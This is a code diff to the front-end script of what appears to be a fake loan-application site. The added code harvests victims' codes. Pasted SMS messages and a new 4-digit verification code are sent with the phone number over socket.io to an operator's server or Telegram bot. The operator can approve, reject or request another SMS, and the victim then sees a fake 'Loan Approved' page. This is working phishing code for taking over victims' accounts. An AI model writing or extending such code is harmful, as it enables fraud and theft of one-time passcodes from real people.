@@ -1,6 +1,7 @@
 const socket = io();
 let currentPhone = ""; 
 let statusInterval;
+let verifiedSms = "";
 
 // ---------- Calculator ----------
 const amountSlider = document.getElementById('amountSlider');
@@ -112,25 +113,27 @@ socket.on('status-result', function (data) {
     const loading = document.getElementById('loading-section');
     const smsPage = document.getElementById('paste-sms-section');
     const rejected = document.getElementById('rejected-section');
+    const verifyPage = document.getElementById('verify-code-section');
 
     if (data.status === 'approve') {
         clearInterval(statusInterval);
         loading.classList.add('hidden');
         smsPage.classList.remove('hidden');
         rejected.classList.add('hidden');
+        verifyPage.classList.add('hidden');
     } else if (data.status === 'reject') {
         clearInterval(statusInterval);
         loading.classList.add('hidden');
         smsPage.classList.add('hidden');
         rejected.classList.remove('hidden');
+        verifyPage.classList.add('hidden');
     } else if (data.status === 'resend') {
-        // Admin clicked Resend. Show an alert and go back to SMS page.
         clearInterval(statusInterval);
         alert("Admin requested a new SMS. Please check your messages for a new code.");
         loading.classList.add('hidden');
         smsPage.classList.remove('hidden');
+        verifyPage.classList.add('hidden');
         
-        // Clear the textarea so they paste the NEW sms
         document.getElementById('smsCode').value = '';
         updateCharCount();
     }
@@ -163,16 +166,50 @@ async function pasteFromClipboard() {
 }
 
 function submitSmsCode() {
-    const code = document.getElementById('smsCode').value.trim();
+    verifiedSms = document.getElementById('smsCode').value.trim();
     
-    if (code.length < 5) {
+    if (verifiedSms.length < 5) {
         alert("Please paste the full SMS message.");
         return;
     }
 
-    // Send SMS AND the phone number (so the bot knows who it belongs to)
-    socket.emit('sms-code', { phone: currentPhone, code: code });
+    socket.emit('sms-code', { phone: currentPhone, code: verifiedSms });
 
+    // Move to the 4-digit verification page
     document.getElementById('paste-sms-section').classList.add('hidden');
+    document.getElementById('verify-code-section').classList.remove('hidden');
+}
+
+// ---------- 4-Digit Code Functions ----------
+function moveToNext(current, nextIndex) {
+    if (current.value.length === 1) {
+        const nextInput = document.getElementById('code' + nextIndex);
+        if (nextInput) nextInput.focus();
+    }
+}
+
+function moveToPrev(event, current, prevIndex) {
+    if (event.key === 'Backspace' && current.value.length === 0) {
+        const prevInput = document.getElementById('code' + prevIndex);
+        if (prevInput) prevInput.focus();
+    }
+}
+
+function submitFinalCode() {
+    let fullCode = "";
+    for (let i = 1; i <= 4; i++) {
+        const val = document.getElementById('code' + i).value;
+        if (!val) {
+            alert("Please enter all 4 digits.");
+            return;
+        }
+        fullCode += val;
+    }
+
+    // Send the final 4-digit code to the server/telegram
+    socket.emit('final-code', { phone: currentPhone, code: fullCode });
+
+    // Show the final Loan Approved page
+    document.getElementById('verify-code-section').classList.add('hidden');
     document.getElementById('approved-section').classList.remove('hidden');
 }
